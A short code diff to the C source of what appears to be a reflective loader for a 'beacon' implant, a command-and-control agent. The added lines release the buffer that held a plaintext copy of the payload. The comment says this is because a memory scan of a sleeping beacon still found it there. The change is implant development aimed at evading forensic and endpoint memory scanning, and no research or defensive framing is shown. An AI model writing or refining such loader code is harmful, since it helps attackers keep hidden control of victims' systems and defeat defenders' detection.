@@ -146,6 +146,14 @@ void bw_entry(void)
 				d[i] = src2[i];
 		}
 	}
+	/* the file image has done its work: from here on everything reads the
+	 * flat copy. It held the whole of this file - the payload included - and
+	 * nothing freed it ever: the beacon's BWCF handoff releases `flat`, not
+	 * this buffer, so a plaintext copy of the payload stayed in private
+	 * memory for the life of the beacon (seen in a scan of a sleeping
+	 * beacon, 2026-12-03: the flat copy gone, this one still there). */
+	VirtualFree(buf, 0, MEM_RELEASE);
+	buf = NULL;
 
 	/* walk the DLL exports for ReflectiveLoader (RVA->raw translated) */
 	lfanew = *(DWORD *)(flat + 0x3C);
